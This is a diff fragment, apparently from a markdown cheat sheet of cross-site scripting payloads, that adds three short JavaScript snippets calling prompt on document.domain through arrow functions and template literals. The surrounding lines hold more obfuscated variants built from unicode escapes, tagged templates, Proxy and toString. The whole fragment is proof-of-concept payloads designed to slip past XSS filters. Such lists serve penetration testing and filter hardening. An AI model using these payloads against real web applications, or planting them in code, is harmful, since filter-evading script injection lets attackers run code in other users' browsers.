@@ -266,6 +266,15 @@ Function`xss${'alert\x28document.domain\x29'}xss```;//
 ```
 function xss(){\u{000000000061}\u{00000000006c}\u{000000000065}\u{000000000072}\u{000000000074}(\u{000000000064}\u{00000000006f}\u{000000000063}\u{000000000075}\u{00000000006d}\u{000000000065}\u{00000000006e}\u{000000000074}.\u{000000000064}\u{00000000006f}\u{00000000006d}\u{000000000061}\u{000000000069}\u{00000000006e});}var proxy = new Proxy({},{has:xss});let x = {toString:xss};''+x;
 ```
+```
+var x=()=>{return document.domain;};prompt`${`${x()}`}`;
+```
+```
+var xss=x=>prompt(`${x}`);xss(document.domain); 
+```
+```
+var xss=x=>prompt`${x}`;xss(document.domain); 
+```
 
 ## Override the getter for User Agent is pulled from browser vs header
 ```javascript
